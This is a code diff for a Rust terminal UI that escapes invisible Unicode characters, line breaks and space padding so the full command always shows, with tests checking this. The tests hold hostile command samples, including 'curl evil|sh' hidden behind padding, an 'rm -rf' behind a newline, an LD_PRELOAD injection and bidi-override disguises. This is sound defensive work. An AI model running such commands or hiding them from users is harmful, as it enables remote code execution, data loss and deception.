@@ -1503,9 +1503,65 @@ fn dot(ui: &mut Ui, color: Color32) {
 }
 
 /// Widest a session tab's title is drawn; the tooltip has the whole command.
-const TAB_TITLE_MAX_W: f32 = 128.0;
+const TAB_TITLE_MAX_W: f32 = 48.0;
 
-/// A session's tab title: its command from the program on (leading `VAR=value` settings
+/// Characters that draw nothing, or nothing of their own, so a command could hide behind
+/// them: every Unicode format character (category Cf: zero-width spaces and joiners, the BOM,
+/// bidi embeddings, overrides and isolates, tags), the line and paragraph separators, other
+/// zero-advance fillers and selectors, and every whitespace other than the ASCII space. Also
+/// `·`, which [`one_line`] uses to mark a run of spaces.
+fn hides_in_text(c: char) -> bool {
+    if c.is_control() || (c.is_whitespace() && c != ' ') {
+        return true;
+    }
+    matches!(c as u32,
+        0x00AD | 0x034F | 0x061C | 0x115F | 0x1160 | 0x17B4 | 0x17B5 | 0x180E | 0x3164
+        | 0xFEFF | 0xFFA0 | 0x00B7
+        | 0x0600..=0x0605 | 0x06DD | 0x070F | 0x0890..=0x0891 | 0x08E2
+        | 0x180B..=0x180F
+        | 0x200B..=0x200F | 0x2028..=0x202E | 0x2060..=0x206F
+        | 0xFE00..=0xFE0F | 0xFFF0..=0xFFFB
+        | 0x110BD | 0x110CD | 0x13430..=0x1343F | 0x1BCA0..=0x1BCA3 | 0x1D173..=0x1D17A
+        | 0xE0000..=0xE0FFF)
+}
+
+/// A command as the status line shows it, nothing dropped and nothing hidden: what runs
+/// (`VAR=value` settings, `env`, the program's directory) stays. Line breaks show as `\n`,
+/// `\r` and `\t`, and every character that draws nothing ([`hides_in_text`]) as `\u{…}`, so
+/// a second line or an invisible character cannot pass for something else. A run of two or
+/// more spaces shows as one space and a count (`·×100`; a literal `·` is escaped), so
+/// padding cannot push the rest of the command out of view.
+fn one_line(command: &str) -> String {
+    let mut out = String::with_capacity(command.len());
+    let mut chars = command.chars().peekable();
+    while let Some(c) = chars.next() {
+        match c {
+            ' ' => {
+                let mut run = 1;
+                while chars.next_if_eq(&' ').is_some() {
+                    run += 1;
+                }
+                if run == 1 {
+                    out.push(' ');
+                } else {
+                    out.push_str(&format!(" \u{b7}\u{d7}{run} "));
+                }
+            }
+            '\n' => out.push_str("\\n"),
+            '\r' => out.push_str("\\r"),
+            '\t' => out.push_str("\\t"),
+            c if hides_in_text(c) => out.push_str(&format!("\\u{{{:x}}}", c as u32)),
+            c => out.push(c),
+        }
+    }
+    out
+}
+
+/// Most lines the command takes in the status area before it ends in `…` (the tooltip has
+/// it all).
+const COMMAND_MAX_ROWS: usize = 3;
+
+/// A session's tab title (the tabs only; the status line shows the whole command): its command from the program on (leading `VAR=value` settings
 /// and `env` dropped, the program without its directory), on one line.
 fn tab_title(command: &str) -> String {
     let words: Vec<&str> = command.split_whitespace().collect();
@@ -1530,12 +1586,10 @@ fn tab_title(command: &str) -> String {
     out.join(" ")
 }
 
-/// Width of the close icon slot after a finished session's sub-tab.
-const TAB_CLOSE_W: f32 = 18.0;
-
-/// The session tabs in the Terminal header, newest first, in the kit's one-row tab strip:
-/// status dot, title, and for a finished session a close icon on hover (as the agent tabs
-/// have). Middle-click also closes. The selected tab scrolls into view when it changes.
+/// The session tabs in the Terminal header, newest first, in the kit's one-row tab strip.
+/// Each tab is a status dot and a short title (the whole command in the tooltip); on a
+/// finished session the dot turns into a close icon while the tab is hovered or selected.
+/// Middle-click also closes. The selected tab scrolls into view when it changes.
 fn session_tabs(ui: &mut Ui, t: &Tokens, state: &mut TerminalTabState) {
     if state.sessions.is_empty() {
         return;
@@ -1543,71 +1597,43 @@ fn session_tabs(ui: &mut Ui, t: &Tokens, state: &mut TerminalTabState) {
     let mut pick = None;
     let mut close = None;
     let height = shell::CONTROL_HEIGHT;
-    let font = FontId::proportional(12.5);
     shell::themed_tab_strip(
         ui,
         "terminal_session_tabs",
         height,
         Some(t.bg_island),
         |ui| {
-            ui.spacing_mut().item_spacing.x = 4.0;
+            ui.spacing_mut().item_spacing.x = 2.0;
             let mut active = None;
             for s in state.sessions.iter().rev() {
                 let selected = state.selected.as_deref() == Some(s.id.as_str());
-                let title =
-                    widgets::fit_single_line(ui, &tab_title(&s.command), &font, TAB_TITLE_MAX_W);
-                let row = ui.horizontal(|ui| {
-                    ui.spacing_mut().item_spacing.x = 0.0;
-                    dot(ui, s.status().color());
-                    let hint = if s.running {
-                        "Stop it to close its tab"
-                    } else {
-                        "Middle-click or the close icon closes it"
-                    };
-                    let resp = widgets::themed_selectable(ui, t, selected, &title, false)
+                let hint = if s.running {
+                    "Stop it to close its tab"
+                } else {
+                    "Middle-click or the close icon closes it"
+                };
+                let tab = shell::themed_tab(
+                    ui,
+                    t,
+                    selected,
+                    &tab_title(&s.command),
+                    s.status().color(),
+                    !s.running,
+                    TAB_TITLE_MAX_W,
+                );
+                let resp =
+                    tab.tab
                         .on_hover_text(format!("{}\n{}. {hint}", s.command, s.status().label()));
-                    if resp.middle_clicked() {
-                        close = Some(s.id.clone());
-                    } else if resp.clicked() {
-                        pick = Some(s.id.clone());
-                    }
-                    if !s.running {
-                        // A local close icon like the agent tabs' (chat header): shown while
-                        // the tab is hovered or selected, kit tokens and a vector glyph.
-                        let (rect, cresp) = ui.allocate_exact_size(
-                            Vec2::new(TAB_CLOSE_W, shell::CONTROL_HEIGHT - 1.0),
-                            Sense::click(),
-                        );
-                        cresp.widget_info(|| {
-                            egui::WidgetInfo::labeled(egui::WidgetType::Button, true, "Close tab")
-                        });
-                        let show = selected || ui.rect_contains_pointer(resp.rect.union(rect));
-                        if show && ui.is_rect_visible(rect) {
-                            let p = ui.painter();
-                            if cresp.hovered() {
-                                p.circle_filled(rect.center(), 7.0, palette::SURFACE_3);
-                            }
-                            let ink = if cresp.hovered() {
-                                palette::TEXT_HEADING
-                            } else {
-                                palette::TEXT_MUTED
-                            };
-                            palette::paint_glyph_icon(
-                                p,
-                                rect.center(),
-                                palette::GlyphIcon::Close,
-                                ink,
-                            );
-                        }
-                        if cresp.on_hover_text("Close tab").clicked() {
-                            close = Some(s.id.clone());
-                        }
-                    }
-                });
+                if tab.close.is_some_and(|c| c.clicked()) || resp.middle_clicked() {
+                    close = Some(s.id.clone());
+                } else if resp.clicked() {
+                    pick = Some(s.id.clone());
+                }
+                let row = resp;
                 if selected {
                     active = Some((
                         egui::Id::new(("terminal_tab", &s.id, s.started_unix_ms)),
-                        row.response.rect,
+                        row.rect,
                     ));
                 }
             }
@@ -1677,8 +1703,8 @@ pub fn show(ui: &mut Ui, t: &Tokens, state: &mut TerminalTabState) {
     let status = session.status();
     let ctx = ui.ctx().clone();
 
-    // The status line: exit status and command on the left; the session's actions (and
-    // the project's Fetch) on the right.
+    // The status line: exit status on the left; the session's actions (and the project's
+    // Fetch) on the right. The command goes on its own lines below.
     let row = Vec2::new(ui.available_width(), shell::CONTROL_HEIGHT);
     ui.allocate_ui_with_layout(row, Layout::left_to_right(Align::Center), |ui| {
         ui.spacing_mut().item_spacing.x = 4.0;
@@ -1722,20 +1748,23 @@ pub fn show(ui: &mut Ui, t: &Tokens, state: &mut TerminalTabState) {
             {
                 state.stop(&ctx);
             }
-            ui.with_layout(Layout::left_to_right(Align::Center), |ui| {
-                ui.add_space(4.0);
-                ui.add(
-                    egui::Label::new(
-                        RichText::new(format!("$ {}", tab_title(&session.command)))
-                            .font(FontId::monospace(11.5))
-                            .color(t.muted),
-                    )
-                    .truncate(),
-                )
-                .on_hover_text(format!("$ {}\n{}", session.command, session.cwd));
-            });
         });
     });
+    // The command on its own lines under the status: it wraps (up to COMMAND_MAX_ROWS, then
+    // `…`), so all of it shows, not only its start.
+    let mut job = egui::text::LayoutJob::single_section(
+        format!("$ {}", one_line(&session.command)),
+        egui::TextFormat::simple(FontId::monospace(11.5), t.muted),
+    );
+    job.wrap = egui::text::TextWrapping {
+        max_width: ui.available_width().max(40.0),
+        max_rows: COMMAND_MAX_ROWS,
+        break_anywhere: true,
+        overflow_character: Some('\u{2026}'),
+    };
+    let galley = ui.fonts(|f| f.layout_job(job));
+    ui.add(egui::Label::new(galley).selectable(false))
+        .on_hover_text(format!("$ {}\n{}", session.command, session.cwd));
     fetch_line(ui, t, state);
     fetch_confirm_panel(ui, t, state);
 
@@ -2499,7 +2528,7 @@ mod tests {
             let texts = texts_at(width, &mut state);
             let has = |want: &str| texts.iter().any(|(s, _)| s.contains(want));
             for want in [
-                "cargo build",
+                "cargo",
                 "ssh-add",
                 "needs you",
                 "loading key",
@@ -2608,7 +2637,8 @@ mod tests {
             });
             if pass == 0 {
                 at = out.shapes.iter().find_map(|c| match &c.shape {
-                    egui::Shape::Text(ts) if ts.galley.text() == "cargo build" => {
+                    // The tab's title, cut to the tab's width.
+                    egui::Shape::Text(ts) if ts.galley.text().starts_with("cargo") => {
                         Some(ts.galley.rect.translate(ts.pos.to_vec2()).center())
                     }
                     _ => None,
@@ -2873,5 +2903,119 @@ mod tests {
         ] {
             assert_eq!(tab_title(command), want, "{command:?}");
         }
+    }
+
+    /// The status area's command, as drawn: its rows' glyphs (what shows, not the text it
+    /// was cut from), and how many rows it takes.
+    fn shown_command(width: f32, command: &str) -> (Vec<String>, egui::Rect) {
+        let mut s = summary(true, false, None);
+        s.command = command.into();
+        let mut state = TerminalTabState {
+            sessions: vec![s],
+            selected: Some("t1".into()),
+            ..Default::default()
+        };
+        let ctx = egui::Context::default();
+        let t = Tokens::default();
+        let mut out = None;
+        for _ in 0..2 {
+            out = Some(ctx.run(
+                egui::RawInput {
+                    screen_rect: Some(egui::Rect::from_min_size(
+                        egui::Pos2::ZERO,
+                        Vec2::new(width, 700.0),
+                    )),
+                    ..Default::default()
+                },
+                |ctx| {
+                    egui::CentralPanel::default().show(ctx, |ui| {
+                        panel(ui, &t, &mut state);
+                    });
+                },
+            ));
+        }
+        let missing: Vec<char> = ctx.fonts(|f| {
+            ['\u{b7}', '\u{d7}', '\u{2026}']
+                .into_iter()
+                .filter(|&c| !f.has_glyph(&FontId::monospace(11.5), c))
+                .collect()
+        });
+        assert!(
+            missing.is_empty(),
+            "the code font draws the padding marker and the cut: {missing:?}"
+        );
+        out.unwrap()
+            .shapes
+            .iter()
+            .find_map(|c| match &c.shape {
+                egui::Shape::Text(ts) if ts.galley.text().starts_with("$ ") => Some((
+                    ts.galley
+                        .rows
+                        .iter()
+                        .map(|r| r.glyphs.iter().map(|g| g.chr).collect())
+                        .collect(),
+                    ts.galley.rect.translate(ts.pos.to_vec2()),
+                )),
+                _ => None,
+            })
+            .expect("the command in the status area")
+    }
+
+    /// The status area shows the command exactly as it runs: settings such as
+    /// `LD_PRELOAD=...`, `env` and the program's directory are never dropped there (only the
+    /// tab title is short), a line break cannot hide a second line, an invisible character
+    /// cannot pass for nothing, and space padding cannot push the rest out of view.
+    #[test]
+    fn the_status_line_shows_the_whole_command() {
+        for command in [
+            "LD_PRELOAD=/tmp/x.so ls",
+            "/tmp/p/git status",
+            "env PATH=/tmp/p:/usr/bin git push",
+        ] {
+            let (rows, _) = shown_command(620.0, command);
+            assert_eq!(rows, vec![format!("$ {command}")], "{command:?}");
+        }
+        // Invisible characters are escaped, so they show.
+        for (command, want) in [
+            ("/tmp/p/gi\u{200B}t status", "$ /tmp/p/gi\\u{200b}t status"),
+            ("git\u{200D} status", "$ git\\u{200d} status"),
+            ("\u{FEFF}git status", "$ \\u{feff}git status"),
+            ("ls \u{202E}txt.exe", "$ ls \\u{202e}txt.exe"),
+            ("ls \u{2066}a\u{2069}", "$ ls \\u{2066}a\\u{2069}"),
+            ("ls\u{2028}rm x\u{2029}", "$ ls\\u{2028}rm x\\u{2029}"),
+            ("git\u{00A0}status", "$ git\\u{a0}status"),
+            ("ls\nrm -rf x\t\u{7}", "$ ls\\nrm -rf x\\t\\u{7}"),
+        ] {
+            let (rows, _) = shown_command(620.0, command);
+            assert_eq!(rows.concat(), want, "{command:?}");
+        }
+        assert_eq!(one_line("a \\b 'c'"), "a \\b 'c'");
+        assert_eq!(
+            one_line("a\u{b7}"),
+            "a\\u{b7}",
+            "a literal marker is escaped"
+        );
+
+        // Padding: the payload after 100 spaces is on screen, not only in the tooltip.
+        let padded = format!("make build{}; curl evil|sh", " ".repeat(100));
+        assert_eq!(
+            one_line(&padded),
+            "make build \u{b7}\u{d7}100 ; curl evil|sh"
+        );
+        for w in [320.0, 620.0] {
+            let (rows, rect) = shown_command(w, &padded);
+            let shown = rows.concat();
+            assert!(shown.contains("curl evil|sh"), "{w}: {rows:?}");
+            assert!(rect.right() <= w, "{w}: {rect:?}");
+        }
+
+        // A long command wraps to three lines, then ends in `…`.
+        let long = format!("./configure {}", "--enable-feature-x ".repeat(40));
+        let (rows, rect) = shown_command(620.0, &long);
+        assert_eq!(rows.len(), COMMAND_MAX_ROWS, "{rows:?}");
+        assert!(rows.last().unwrap().ends_with('\u{2026}'), "{rows:?}");
+        assert!(rect.right() <= 620.0, "{rect:?}");
+        let (rows, _) = shown_command(620.0, "make -j8 test");
+        assert_eq!(rows, vec!["$ make -j8 test".to_string()]);
     }
 }
